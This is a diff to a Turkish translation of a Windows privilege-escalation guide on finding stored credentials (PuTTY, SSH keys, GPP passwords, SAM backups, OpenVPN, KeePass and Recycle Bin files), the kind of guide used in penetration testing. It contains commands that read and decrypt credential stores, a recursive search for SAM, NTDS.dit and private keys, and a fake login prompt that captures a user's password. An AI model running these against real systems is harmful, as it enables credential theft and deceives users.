+Ayrı `Openfire\conf\openfire.xml` dosyası, harici bir veritabanı kullanıldığında bile yönetici konsolunun yapılandırılmış bağlantı noktalarını ve bağlanma arayüzünü ortaya çıkarabilir. Openfire genellikle yönetici konsolunu döngüsel arabirime bağlar; dinleyici çalışıyorsa yerel bir hesap yine de bu adrese erişebilir. Gerçek dinleyiciyi, yetkili yönetici rolünü, eklenti yükleme politikasını ve Openfire hizmetinin kimliğini birlikte denetleyin. Eklenti yükleyebilen bir yönetici, eklenti kodunun hizmet bağlamında çalışmasına neden olabilir; hizmet LocalSystem olarak çalışıyorsa bu bağlam yüksek ayrıcalıklara sahip olabilir. Eşleşen bir hesap parolası veya okunabilir bir yapılandırma yolu tek başına yönetici konsoluna erişimi ya da kod yürütmeyi kanıtlamaz. Sağlayıcının [kurulum ve eklenti yönetimi kılavuzuna](https://download.igniterealtime.org/openfire/docs/latest/documentation/install-guide.html) ve [eklenti yükleme API özelliğine](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/admin/servlet/PluginServlet.html) bakın.
 
-### Adli inceleme yönetim sunucusu yapılandırması
+### <span class="translation-source-anchor" id="forensic-management-server-configuration"></span>Adli inceleme yönetim sunucusu yapılandırması
 
-Genellikle `server.config.yaml` adı verilen Velociraptor sunucu yapılandırmaları, dahili CA'nın `CA.private_key` anahtarını içerebilir. Daha düşük ayrıcalıklı bir kullanıcı bu anahtarı okuyabiliyorsa bir API istemci sertifikası oluşturabilir. Bunun daha yüksek ayrıcalıklara yol açıp açmayacağı sunucunun kullanıcı rollerine, API erişilebilirliğine ve sunucunun ya da hedef aracının çalıştığı kimliğe bağlıdır. İstemci yapılandırması farklı malzeme içerir; bir istemci yapılandırması bulmak sunucu CA'sına erişimi kanıtlamaz. Bazı dağıtımlarda CA özel anahtarı çevrimdışı tutulur; bu nedenle okunabilir bir sunucu yapılandırmasında imzalama anahtarı bulunmayabilir.
+Genellikle `server.config.yaml` olarak adlandırılan Velociraptor sunucu yapılandırmaları, dahili CA'nın `CA.private_key` öğesini içerebilir. Daha düşük ayrıcalıklı bir kullanıcı bu anahtarı okuyabiliyorsa API istemci sertifikası oluşturabilir. Bunun daha yüksek ayrıcalıklara yol açıp açmayacağı sunucunun kullanıcı rollerine, API erişilebilirliğine ve sunucunun veya hedef aracının hangi kimlikle çalıştığına bağlıdır. İstemci yapılandırması farklı bilgiler içerir; böyle bir yapılandırmanın bulunması sunucu CA'sına erişimi kanıtlamaz. Bazı dağıtımlarda CA özel anahtarı çevrimdışı tutulur; bu nedenle okunabilir bir sunucu yapılandırmasında imzalama anahtarı bulunmayabilir.
 
-Bir Windows sunucusunda, kurulum dizinindeki **sunucu** yapılandırmasının ve korumalı yedek kopyaların ACL'sini inceleyin. Olası konumlardan biri `%ProgramFiles%\VelociraptorServer\server.config.yaml` konumudur; farklıysa hizmet için yapılandırılmış yolu kullanın. Geçerli kimliğin dosyayı okuyabildiğini ve `CA.private_key` değerinin gerçekten mevcut olduğunu doğrulayın. Özel anahtarı günlüklerde veya envanter çıktısında yazdırmaktan kaçının. Satıcının `config api_client` iş akışı, istemci sertifikası oluşturmak için CA anahtarını kullanır; ancak etkili bir sunucu tarafı rolü de gerekir. Böyle bir rol oluşturmak veya değiştirmek, veri deposuna yazma erişimi ya da yeniden başlatma gerektirebilir. Bu yazma işlemleri mümkün olmasa bile mevcut ayrıcalıklı bir sunucu kimliği bir erişim yolu sağlayabilir. Yürütme haklarına sahip API sorguları, ilgili sunucu veya aracı bağlamında çalışır; bu bağlam yüksek ayrıcalıklara sahip olabilir.
+Bir Windows sunucusunda, kurulum dizinindeki **sunucu** yapılandırmasının ve korumalı yedek kopyaların ACL'sini inceleyin. Olası konumlardan biri `%ProgramFiles%\VelociraptorServer\server.config.yaml` dizinidir; farklıysa hizmet için yapılandırılmış yolu kullanın. Geçerli kimliğin dosyayı okuyabildiğini ve `CA.private_key` öğesinin gerçekten mevcut olduğunu doğrulayın. Özel anahtarı günlüklerde veya numaralandırma çıktısında göstermeyin. Satıcının `config api_client` iş akışı, istemci sertifikası oluşturmak için CA anahtarını kullanır; ancak sunucu tarafında etkin bir rol de gerekir. Böyle bir rol oluşturmak veya değiştirmek, veri deposuna yazma erişimi ya da sunucunun yeniden başlatılmasını gerektirebilir. Mevcut ayrıcalıklı bir sunucu kimliği, bu yazma işlemleri yapılamadığında bile bir yol sunabilir. Yürütme haklarına sahip API sorguları, ilgili sunucu veya aracı bağlamında çalışır; bu bağlamda yüksek ayrıcalıklar bulunabilir.
 
-Sunucu yapılandırmasını ve yedeklerini kısıtlayıcı ACL'lerle koruyun, mümkün olduğunda CA imzalama anahtarını çevrimdışı tutun ve API rollerini ve dinleyici erişimini sınırlandırın. [Velociraptor API belgelerine](https://docs.velociraptor.app/docs/server_automation/server_api/) ve [güvenlik yapılandırması kılavuzuna](https://docs.velociraptor.app/docs/deployment/security/) bakın.
+Sunucu yapılandırmasını ve yedeklerini kısıtlayıcı ACL'lerle koruyun, mümkünse CA imzalama anahtarını çevrimdışı tutun ve API rollerini ve dinleyici erişimini sınırlandırın. [Velociraptor API belgelerine](https://docs.velociraptor.app/docs/server_automation/server_api/) ve [güvenlik yapılandırma kılavuzuna](https://docs.velociraptor.app/docs/deployment/security/) bakın.
 
-### Putty Kimlik Bilgileri
+### <span class="translation-source-anchor" id="putty-creds"></span>Putty Kimlik Bilgileri
 
 ```bash
 reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s | findstr "HKEY_CURRENT_USER HostName PortNumber UserName PublicKeyFile PortForwardings ConnectionSharing ProxyPassword ProxyUsername" #Check the values saved in each session, user/password could be there
 ```
 
-Solar-PuTTY ayrı bir oturum yöneticisidir. Yerel şifreli deposu `%APPDATA%\SolarWinds\FreeTools\Solar-PuTTY\data.dat` konumunda bulunabilir; dışa aktarılmış bir oturum yedeği `sessions-backup.dat` olarak adlandırılabilir ve başka bir konumda saklanabilir. [SolarWinds'in dışa aktarma kılavuzu](https://thwack.solarwinds.com/discussion/comment/115591), dışa aktarımların parolayla şifrelendiğini ve oturumları, anahtarları, komut dosyalarını, etiketleri ve ilişkileri içerebildiğini belirtir; [destek forumunda](https://thwack.solarwinds.com/discussion/4520/saved-session-lost) yerel depo tanımlanmıştır. Önce dosya izinlerini ve yolları kontrol edin. Bu dosyalardan herhangi birini bulmak, parolasını ortaya çıkarmaz veya kayıtlı kimlik bilgilerinin hâlâ geçerli olduğunu ya da daha yüksek ayrıcalıklara sahip olduğunu kanıtlamaz.
+Solar-PuTTY ayrı bir oturum yöneticisidir. Yerel şifrelenmiş deposu `%APPDATA%\SolarWinds\FreeTools\Solar-PuTTY\data.dat` konumunda olabilir; dışa aktarılan oturum yedeği ise `sessions-backup.dat` olarak adlandırılıp başka bir yere kaydedilebilir. [SolarWinds'in dışa aktarma kılavuzunda](https://thwack.solarwinds.com/discussion/comment/115591), dışa aktarımların parolayla şifrelendiği ve oturumlar, anahtarlar, betikler, etiketler ve ilişkiler içerebileceği belirtiliyor; [destek forumunda](https://thwack.solarwinds.com/discussion/4520/saved-session-lost) ise yerel deponun konumu belirtiliyor. Önce dosya izinlerini ve yolları kontrol edin. Bu dosyalardan herhangi birini bulmak, parolasını ortaya çıkarmaz veya kaydedilmiş herhangi bir kimlik bilgisinin hâlâ geçerli olduğunu ya da daha yüksek ayrıcalıklara sahip olduğunu kanıtlamaz.
 
-### Putty SSH Host Keys
+### <span class="translation-source-anchor" id="putty-ssh-host-keys"></span>Putty SSH Ana Bilgisayar Anahtarları
 
 ```
 reg query HKCU\Software\SimonTatham\PuTTY\SshHostKeys\
 ```
 
-### Kayıt defterindeki SSH anahtarları
+### <span class="translation-source-anchor" id="ssh-keys-in-registry"></span>Kayıt defterindeki SSH anahtarları
 
-SSH özel anahtarları `HKCU\Software\OpenSSH\Agent\Keys` kayıt defteri anahtarında saklanabilir; bu nedenle burada ilginç bir şey olup olmadığını kontrol etmelisiniz:
+SSH özel anahtarları `HKCU\Software\OpenSSH\Agent\Keys` kayıt defteri anahtarında saklanabilir; bu nedenle orada ilginç bir şey olup olmadığını kontrol edin:
 
 ```bash
 reg query 'HKEY_CURRENT_USER\Software\OpenSSH\Agent\Keys'
 ```
 
-Bu yolun içinde herhangi bir kayıt bulursanız, bu muhtemelen kaydedilmiş bir SSH anahtarıdır. Şifrelenmiş olarak saklanır ancak [https://github.com/ropnop/windows_sshagent_extract](https://github.com/ropnop/windows_sshagent_extract) kullanılarak kolayca çözülebilir.\
+Bu yolda herhangi bir girdi bulursanız, bu muhtemelen kaydedilmiş bir SSH anahtarıdır. Şifrelenmiş olarak saklanır, ancak [https://github.com/ropnop/windows_sshagent_extract](https://github.com/ropnop/windows_sshagent_extract) kullanılarak kolayca çözülebilir.\
 Bu teknik hakkında daha fazla bilgi: [https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)<sup>[[37]](#references)</sup>
 
-`ssh-agent` hizmeti çalışmıyorsa ve açılışta otomatik olarak başlamasını istiyorsanız şunu çalıştırın:
+`ssh-agent` hizmeti çalışmıyorsa ve açılışta otomatik olarak başlamasını istiyorsanız şu komutu çalıştırın:
 
 ```bash
 Get-Service ssh-agent | Set-Service -StartupType Automatic -PassThru | Start-Service
 ```
 
 > [!TIP]
-> Bu tekniğin artık geçerli olmadığı anlaşılıyor. Bazı ssh anahtarları oluşturup bunları `ssh-add` ile eklemeyi ve ssh kullanarak bir makineye giriş yapmayı denedim. HKCU\Software\OpenSSH\Agent\Keys kayıt defteri anahtarı mevcut değil ve procmon, asimetrik anahtar kimlik doğrulaması sırasında `dpapi.dll` kullanımını tespit etmedi.
+> Bu teknik artık geçerli değil gibi görünüyor. Bazı SSH anahtarları oluşturup `ssh-add` ile ekledim ve SSH üzerinden bir makinede oturum açtım. Kayıt defteri HKCU\Software\OpenSSH\Agent\Keys mevcut değil ve Procmon, asimetrik anahtar kimlik doğrulaması sırasında `dpapi.dll` kullanımını tespit etmedi.
 
-### Gözetimsiz dosyalar
+### <span class="translation-source-anchor" id="unattended-files"></span>Katılımsız dosyalar
 
 ```
 C:\Windows\sysprep\sysprep.xml
@@ -1739,7 +1740,7 @@ Bu dosyaları **metasploit** kullanarak da arayabilirsiniz: _post/windows/gather
     </UserAccounts>
 ```
 
-### SAM & SYSTEM yedekleri
+### <span class="translation-source-anchor" id="sam--system-backups"></span>SAM ve SYSTEM yedekleri
 
 ```bash
 # Usually %SYSTEMROOT% = C:\Windows
@@ -1751,9 +1752,9 @@ Bu dosyaları **metasploit** kullanarak da arayabilirsiniz: _post/windows/gather
 %SYSTEMROOT%\System32\config\RegBack\system
 ```
 
-Okunabilir Windows Imaging (`.wim`) yedekleme dosyaları çevrimdışı `SAM`, `SECURITY` ve `SYSTEM` hive'ları da içerebilir. Yerel olarak erişilebilen yedekleme veya imaj dizinlerine öncelik verin ve herhangi bir şeyi çıkarmadan önce imajın **üye adlarını** inceleyin; yalnızca `.wim` dosya adı hive'ların açığa çıktığını kanıtlamaz ve yaygın `install.wim`, `boot.wim` ve kurtarma imajları çoğunlukla yanıltıcı izlerdir. SMB paylaşımı ayrı bir erişim yoludur ve yalnızca bu paylaşım kapsam dahilindeyse kontrol edilmelidir. Microsoft'un [Windows imajı rehberine](https://learn.microsoft.com/en-us/windows-hardware/manufacture/desktop/work-with-windows-images) ve [registry hive dosya başvurusuna](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-hives) bakın.
+Okunabilir Windows Görüntüleme (`.wim`) yedekleme dosyaları çevrimdışı `SAM`, `SECURITY` ve `SYSTEM` hive'larını da içerebilir. Yerel olarak erişilebilen yedekleme veya görüntü dizinlerine öncelik verin ve herhangi bir şeyi çıkarmadan önce bir görüntünün **üye adlarını** inceleyin; yalnızca `.wim` dosya adının bulunması hive'ların açığa çıktığını kanıtlamaz ve standart `install.wim`, `boot.wim` ve kurtarma görüntüleri sık rastlanan yanıltıcı izlerdir. SMB paylaşımı ayrı bir erişim yoludur ve yalnızca söz konusu paylaşım kapsam içindeyse kontrol edilmelidir. Microsoft'un [Windows imajı kılavuzuna](https://learn.microsoft.com/en-us/windows-hardware/manufacture/desktop/work-with-windows-images) ve [kayıt defteri kovanı dosyası başvurusuna](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-hives) bakın.
 
-### Cloud Kimlik Bilgileri
+### <span class="translation-source-anchor" id="cloud-credentials"></span>Bulut Kimlik Bilgileri
 
 ```bash
 #From user home
@@ -1765,17 +1766,17 @@ AppData\Roaming\gcloud\access_tokens.db
 .azure\azureProfile.json
 ```
 
-### McAfee SiteList.xml
+### <span class="translation-source-anchor" id="mcafee-sitelistxml"></span>McAfee Site Listesi.xml
 
-**SiteList.xml** adlı bir dosya arayın
+**SiteList.xml** adlı bir dosyayı arayın
 
-### Önbelleğe Alınmış GPP Parolası
+### <span class="translation-source-anchor" id="cached-gpp-password"></span>Önbelleğe Alınmış GPP Parolası
 
-Daha önce, Group Policy Preferences (GPP) aracılığıyla bir makine grubuna özel yerel yönetici hesapları dağıtılmasına olanak tanıyan bir özellik mevcuttu. Ancak bu yöntemin ciddi güvenlik açıkları vardı. İlk olarak, SYSVOL içinde XML dosyaları olarak depolanan Group Policy Objects (GPO), herhangi bir etki alanı kullanıcısı tarafından erişilebilirdi. İkinci olarak, bu GPP'lerde AES256 ile şifrelenmiş ve varsayılan anahtarı herkesçe bilinen parolaların şifresi, kimliği doğrulanmış herhangi bir kullanıcı tarafından çözülebilirdi. Bu, kullanıcıların yükseltilmiş ayrıcalıklar elde etmesine olanak tanıyabileceğinden ciddi bir risk oluşturuyordu.
+Daha önce, Grup İlkesi Tercihleri (GPP) aracılığıyla bir makine grubuna özel yerel yönetici hesaplarının dağıtılmasını sağlayan bir özellik vardı. Ancak bu yöntemin önemli güvenlik açıkları vardı. İlk olarak, SYSVOL'da XML dosyaları olarak depolanan Grup İlkesi Nesnelerine (GPO'lar) etki alanındaki tüm kullanıcılar erişebiliyordu. İkinci olarak, GPP'lerdeki ve herkese açık olarak belgelenmiş varsayılan bir anahtar kullanılarak AES256 ile şifrelenmiş parolaların şifresi, kimliği doğrulanmış tüm kullanıcılar tarafından çözülebiliyordu. Bu ciddi bir risk oluşturuyordu; çünkü kullanıcıların daha yüksek ayrıcalıklar elde etmesine olanak tanıyabilirdi.
 
-Bu riski azaltmak için, boş olmayan bir "cpassword" alanı içeren yerel önbelleğe alınmış GPP dosyalarını tarayan bir işlev geliştirildi. Böyle bir dosya bulunduğunda işlev, parolanın şifresini çözer ve özel bir PowerShell nesnesi döndürür. Bu nesne, GPP ve dosyanın konumu hakkında ayrıntılar içererek bu güvenlik açığının tespit edilmesine ve giderilmesine yardımcı olur.
+Bu riski azaltmak için, boş olmayan bir "cpassword" alanı içeren yerel olarak önbelleğe alınmış GPP dosyalarını tarayan bir işlev geliştirildi. Böyle bir dosya bulunduğunda işlev parolanın şifresini çözer ve özel bir PowerShell nesnesi döndürür. Bu nesne, güvenlik açığının belirlenmesine ve giderilmesine yardımcı olmak için GPP ve dosyanın konumu hakkında ayrıntılar içerir.
 
-Bu dosyaları bulmak için `C:\ProgramData\Microsoft\Group Policy\history` veya _**C:\Documents and Settings\All Users\Application Data\Microsoft\Group Policy\history** (W Vista öncesi)_ konumunda arama yapın:
+Bu dosyaları `C:\ProgramData\Microsoft\Group Policy\history` konumunda veya _**C:\Documents ve Settings\All Users\Application Data\Microsoft\Group Policy\history** (W Vista öncesi)_ konumunda arayın:
 
 - Groups.xml
 - Services.xml
@@ -1791,13 +1792,13 @@ Bu dosyaları bulmak için `C:\ProgramData\Microsoft\Group Policy\history` veya 
 gpp-decrypt j1Uyj3Vx8TY9LtLZil2uAuZkFQA/4latT76ZwgdHdhw
 ```
 
-crackmapexec kullanarak parolaları elde etme:
+Parolaları almak için crackmapexec kullanma:
 
 ```bash
 crackmapexec smb 10.10.10.10 -u username -p pwd -M gpp_autologin
 ```
 
-### IIS Web Config
+### <span class="translation-source-anchor" id="iis-web-config"></span>IIS Web Yapılandırması
 
 ```bash
 Get-Childitem –Path C:\inetpub\ -Include web.config -File -Recurse -ErrorAction SilentlyContinue
@@ -1826,18 +1827,18 @@ Kimlik bilgileri içeren web.config örneği:
 </authentication>
 ```
 
-### IIS webroot'undaki yedek arşivleri
+### <span class="translation-source-anchor" id="backup-archives-in-an-iis-webroot"></span>IIS web kök dizinindeki yedek arşivler
 
-Doğrudan web üzerinden sunulan bir webroot'a yerleştirilmiş eski bir ZIP yedeği, önceki yapılandırma dosyalarını ve yeniden kullanılabilir kimlik bilgilerini açığa çıkarabilir. Bu durumu bir güvenlik açığı olarak değerlendirmeden önce sitenin yapılandırılmış fiziksel yolunu ve arşive HTTP üzerinden gerçekten erişilip erişilemediğini kontrol edin. Varsayılan `C:\inetpub\wwwroot` yolu yalnızca olası bir konumdur. Hızlı bir yerel envanter, arşivleri açmadan adları ve boyutları listeleyebilir:
+Sunulan bir web kök dizinine doğrudan yerleştirilmiş eski bir ZIP yedeği, önceki yapılandırma dosyalarını ve yeniden kullanılabilir kimlik bilgilerini açığa çıkarabilir. Bunu bir veri açığı olarak değerlendirmeden önce sitenin yapılandırılmış fiziksel yolunu ve arşivin HTTP üzerinden gerçekten erişilebilir olup olmadığını kontrol edin. Varsayılan `C:\inetpub\wwwroot` yolu yalnızca olası bir konumdur. Hızlı bir yerel envanter, arşivleri açmadan adları ve boyutları listeleyebilir:
 
 ```powershell
 Get-ChildItem -LiteralPath 'C:\inetpub\wwwroot' -File -Filter '*.zip' -ErrorAction SilentlyContinue |
   Where-Object Name -Match 'backup' | Select-Object Name, Length
 ```
 
-Bir arşivin adı, içinde bir sır bulunduğunu veya kurtarılan bir kimlik bilgisinin daha yüksek ayrıcalıklar sağladığını kanıtlamaz.
+Bir arşiv adı, içinde gizli bilgi bulunduğunu veya kurtarılan bir kimlik bilgisinin daha yüksek ayrıcalıklar sağladığını kanıtlamaz.
 
-### OpenVPN kimlik bilgileri
+### <span class="translation-source-anchor" id="openvpn-credentials"></span>OpenVPN kimlik bilgileri
 
 ```csharp
 Add-Type -AssemblyName System.Security
@@ -1859,7 +1860,7 @@ foreach ($item in $items)
 }
 ```
 
-### Logs
+### <span class="translation-source-anchor" id="logs"></span>Günlükler
 
 ```bash
 # IIS
@@ -1869,9 +1870,9 @@ C:\inetpub\logs\LogFiles\*
 Get-Childitem –Path C:\ -Include access.log,error.log -File -Recurse -ErrorAction SilentlyContinue
 ```
 
-### Kimlik bilgilerini isteyin
+### <span class="translation-source-anchor" id="ask-for-credentials"></span>Kimlik bilgilerini isteyin
 
-Kullanıcının kimlik bilgilerini veya başka bir kullanıcının kimlik bilgilerini bilebileceğini düşünüyorsanız, ondan bunları **her zaman isteyebilirsiniz** (istemciden **kimlik bilgilerini** doğrudan **istemek** gerçekten **risklidir**):
+Gerekli bilgilere sahip olabileceğini düşünüyorsanız kullanıcıdan **kendi kimlik bilgilerini, hatta başka bir kullanıcının kimlik bilgilerini girmesini her zaman isteyebilirsiniz** (istemciden doğrudan **kimlik bilgilerini** **istemek** gerçekten **risklidir**):
 
 ```bash
 $cred = $host.ui.promptforcredential('Failed Authentication','',[Environment]::UserDomainName+'\'+[Environment]::UserName,[Environment]::UserDomainName); $cred.getnetworkcredential().password
@@ -1881,9 +1882,9 @@ $cred = $host.ui.promptforcredential('Failed Authentication','',[Environment]::U
 $cred.GetNetworkCredential() | fl
 ```
 
-### **Kimlik bilgileri içerebilecek dosya adları**
+### <span class="translation-source-anchor" id="possible-filenames-containing-credentials"></span>**Kimlik bilgileri içerebilecek olası dosya adları**
 
-Bir zamanlar **parolaları** **açık metin** veya **Base64** biçiminde içeren bilinen dosyalar
+Bir süre önce **açık metin** veya **Base64** biçiminde **parolalar** içerdiği bilinen dosyalar
 
 ```bash
 $env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history
@@ -1950,7 +1951,7 @@ TypedURLs       #IE
 %USERPROFILE%\LocalS~1\Tempor~1\Content.IE5\index.dat
 ```
 
-#### Password Safe uzantısı olmadan dosya adı listesi varyantı
+#### <span class="translation-source-anchor" id="filename-list-variant-without-the-password-safe-extension"></span>Password Safe uzantısı olmayan dosya listesi varyantı
 
 ```bash
 $env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history
@@ -2016,18 +2017,18 @@ TypedURLs       #IE
 %USERPROFILE%\LocalS~1\Tempor~1\Content.IE5\index.dat
 ```
 
-Password Safe v3 veritabanıları yaygın olarak `.psafe3` uzantısını kullanır. Eşleşen bir dosya adını şifrelenmiş kasa adayı olarak değerlendirin; dosyanın bulunması, onu okuyabileceğinizi, kilidini açabileceğinizi veya içinde kayıtlı kimlik bilgilerini kullanabileceğinizi göstermez. Bu tür dosyaların nerede saklandığını incelerken erişilebilir kullanıcı profillerini ve yapılandırılmış dosya paylaşım köklerini kontrol edin.
+Password Safe v3 veritabanlarında genellikle `.psafe3` uzantısı kullanılır. Eşleşen bir dosya adını şifrelenmiş bir kasa adayı olarak değerlendirin; bu dosyanın bulunması, dosyayı okuyabileceğiniz, kilidini açabileceğiniz veya içinde saklanan kimlik bilgilerini kullanabileceğiniz anlamına gelmez. Bu tür dosyaların nerede saklandığını incelerken erişilebilir kullanıcı profillerini ve yapılandırılmış dosya paylaşım kök dizinlerini kontrol edin.
 
-Okunabilir bir KeePass `.kdbx` dosyası da yalnızca şifrelenmiş kasa için bir ipucudur. Kilidini açmak için gerçek ana parola ve yapılandırılmış tüm anahtar dosyası veya hesap faktörleri gerekir. Yetkili bir incelemede bir girişte LM:NT hash çifti bulunursa, [pass-the-hash](../ntlm/README.md#pass-the-hash) yöntemini değerlendirmeden önce adı geçen hesabı ve NT hash'inin hedefin NTLM hizmeti tarafından hâlâ geçerli kabul edilip edilmediğini doğrulayın. Bir kasa girdisi kendi başına Administrator veya SYSTEM hakları sağlamaz; uzaktan hizmet erişiminin, hesap haklarının ve ayrı bir hizmet çalıştırma adımının da mevcut olması gerekir. Envanterde veritabanını veya kayıtlı kimlik bilgilerini yazdırmak yerine kasa yolunu ve okunabilirlik durumunu bildirin.
+Okunabilir bir KeePass `.kdbx` dosyası da yalnızca şifrelenmiş bir kasa için ipucudur. Kilidini açmak için gerçek ana parola ve yapılandırılmış tüm anahtar dosyası veya hesap faktörleri gerekir. Yetkili bir incelemede bir girdide LM:NT karma çifti bulunursa, [karma ile kimlik doğrulamayı](../ntlm/README.md#pass-the-hash) değerlendirmeden önce adı geçen hesabı ve NT karmasının güncel olup olmadığını ve hedefin NTLM hizmeti tarafından kabul edilip edilmediğini doğrulayın. Bir kasa girdisi tek başına Administrator veya SYSTEM hakları sağlamaz; uzaktan hizmet erişiminin, hesap haklarının ve ayrı bir hizmet yürütme adımının da geçerli olması gerekir. Envanter raporunda kasa yolu ve okunabilirlik belirtilmeli, veritabanı veya saklanan kimlik bilgileri yazdırılmamalıdır.
 
-Önerilen tüm dosyaları arayın:
+Önerilen dosyaların tümünde arama yapın:
 
 ```
 cd C:\
 dir /s/b /A:-D RDCMan.settings == *.rdg == *_history* == httpd.conf == .htpasswd == .gitconfig == .git-credentials == Dockerfile == docker-compose.yml == access_tokens.db == accessTokens.json == azureProfile.json == appcmd.exe == scclient.exe == *.gpg$ == *.pgp$ == *config*.php == elasticsearch.y*ml == kibana.y*ml == *.p12$ == *.cer$ == known_hosts == *id_rsa* == *id_dsa* == *.ovpn == tomcat-users.xml == web.config == *.kdbx == *.psafe3 == KeePass.config == Ntds.dit == SAM == SYSTEM == security == software == FreeSSHDservice.ini == sysprep.inf == sysprep.xml == *vnc*.ini == *vnc*.c*nf* == *vnc*.txt == *vnc*.xml == php.ini == https.conf == https-xampp.conf == my.ini == my.cnf == access.log == error.log == server.xml == ConsoleHost_history.txt == pagefile.sys == NetSetup.log == iis6.log == AppEvent.Evt == SecEvent.Evt == default.sav == security.sav == software.sav == system.sav == ntuser.dat == index.dat == bash.exe == wsl.exe 2>nul | findstr /v ".dll"
 ```
 
-#### Password Safe uzantısı olmayan arama komutu varyantı
+#### <span class="translation-source-anchor" id="search-command-variant-without-the-password-safe-extension"></span>Password Safe uzantısı olmayan arama komutu varyantı
 
 ```
 cd C:\
@@ -2038,19 +2039,19 @@ dir /s/b /A:-D RDCMan.settings == *.rdg == *_history* == httpd.conf == .htpasswd
 Get-Childitem –Path C:\ -Include *unattend*,*sysprep* -File -Recurse -ErrorAction SilentlyContinue | where {($_.Name -like "*.xml" -or $_.Name -like "*.txt" -or $_.Name -like "*.ini")}
 ```
 
-### Geri Dönüşüm Kutusu'ndaki kimlik bilgileri
+### <span class="translation-source-anchor" id="credentials-in-the-recyclebin"></span>Geri Dönüşüm Kutusu'ndaki kimlik bilgileri
 
-Kimlik bilgilerini bulmak için Kutuyu da kontrol etmelisiniz.
+İçindeki kimlik bilgilerini aramak için Kutuyu da kontrol etmelisiniz
 
-Silinmiş yedekleri ve yapılandırma arşivlerini, ayrıca adında açıkça kimlik bilgilerinden söz eden dosyaları bulmak için erişebildiğiniz Geri Dönüşüm Kutusu girdilerini kontrol edin. Kullanışlı bir `.7z`, `.zip` veya `.rar` yedeği aylar öncesinden kalmış ve sıradan bir dosya adına sahip olabilir. Windows, özgün yolu ve silinme zamanını bir `$I` kaydında, silinmiş dosyayı ise bunun eşleşen `$R` girdisinde saklar; bir arşivi açmadan önce meta verileri ve mevcut kimliğin okuma erişimini inceleyin. Görünürlük birime, kullanıcı SID'sine ve dosya izinlerine bağlıdır; bu nedenle boş bir liste, kurtarılabilir bir yedek olmadığını kanıtlamaz. Arşiv adını, geçerli bir gizli bilgi içerdiğinin kanıtı olarak değil, incelenmesi gereken bir aday olarak değerlendirin.
+Silinmiş yedekleri ve yapılandırma arşivlerini, ayrıca adında açıkça kimlik bilgilerinden söz edilen dosyaları bulmak için erişilebilir Geri Dönüşüm Kutusu öğelerini de kontrol edin. İşe yarayabilecek bir `.7z`, `.zip` veya `.rar` yedek dosyası aylar öncesine ait olabilir ve sıradan bir dosya adına sahip olabilir. Windows, özgün yolu ve silinme zamanını bir `$I` kaydında, silinen dosyayı ise eşleşen `$R` girdisinde saklar; bir arşivi açmadan önce meta verileri ve mevcut kimliğin okuma erişimini inceleyin. Görünürlük birime, kullanıcı SID'sine ve dosya izinlerine bağlıdır; bu nedenle boş bir liste, kurtarılabilir bir yedek bulunmadığını kanıtlamaz. Arşiv adını, geçerli bir sır içerdiğinin kanıtı olarak değil, incelenecek bir aday olarak değerlendirin.
 
-Erişilebilir, silinmiş bir `.pfx` dosyası **code-signing** için de bir ipucu olabilir. Erişilebilir bir özel anahtar içeriyorsa bu anahtar, değiştirilmiş bir PowerShell betiğini imzalayabilir; [PowerShell, özel anahtara sahip bir code-signing sertifikası gerektirir](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/set-authenticodesignature) ve [AppLocker publisher kuralları, imzalayanın kimliğini ve kural kapsamını değerlendirir](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/understanding-the-publisher-rule-condition-in-applocker). Hesaplar arası yürütme için mevcut kimliğin tam olarak ilgili betiği değiştirebilmesi, etkin bir kuralın betik ve hedef hesap için oluşan imzayı kabul etmesi, ayrıca daha yüksek ayrıcalıklı bir zamanlanmış görevin veya başka bir tüketicinin bu betiği gerçekten çalıştırması gerekir. Tek başına `.pfx` dosya adı, sertifika konusu veya yazılabilir bir betik bu zinciri kanıtlamaz. Özel anahtar materyalini açmadan veya görevi tetiklemeden önce meta verileri, ACL'leri, ilkeyi ve zamanlanmış komutu inceleyin.
+Erişilebilir, silinmiş bir `.pfx` dosyası **kod imzalama** için de bir ipucu olabilir. Erişilebilir bir özel anahtar içeriyorsa, bu anahtar değiştirilmiş bir PowerShell betiğini imzalayabilir; [PowerShell, özel anahtara sahip bir kod imzalama sertifikası gerektirir](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/set-authenticodesignature), ve [AppLocker yayıncı kuralları, imzalayanın kimliğini ve kural kapsamını değerlendirir](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/understanding-the-publisher-rule-condition-in-applocker). Hesaplar arası yürütme için geçerli kimliğin tam olarak ilgili betiği değiştirebilmesi, ortaya çıkan imzayı betik ve hedef hesap için kabul eden etkin bir kural ve betiği gerçekten çalıştıran bir zamanlanmış görev ya da daha yüksek ayrıcalıklı başka bir tüketici gerekir. Tek başına bir `.pfx` dosya adı, sertifika konusu veya yazılabilir betik bu zinciri kanıtlamaz. Özel anahtar materyalini açmadan veya görevi tetiklemeden önce meta verileri, ACL'leri, ilkeyi ve zamanlanmış komutu inceleyin.
 
-Kimlik bilgilerine dair ipuçları için erişebildiğiniz mesajlaşma istemcisi profil veritabanlarını, notları ve alınan dosyaları da inceleyin. Bir BitLocker kurtarma dışa aktarımı HTML veya TXT biçiminde, bazen de adlandırılmış bir yedekleme arşivinin içinde saklanabilir. Bu tür materyaller, eski yedekleri içeren ayrı bir şifreli veri birimine erişim sağlayabilir; birimi ve arşivi yalnızca erişim yetkiniz varsa inceleyin. Bir yedek `NTDS.dit` içeriyorsa çevrimdışı etki alanı kimlik bilgilerini kurtarmak için, [yedekleme ve ayrıcalıklı gruplar iş akışında](../active-directory-methodology/privileged-groups-and-token-privileges.md) açıklandığı üzere eşleşen `SYSTEM` hive'ı da gerekir. Dosya adları ve kilitli bir birim, tek başına kullanılabilir bir kurtarma anahtarının veya etki alanı yedeğinin varlığını kanıtlamaz.
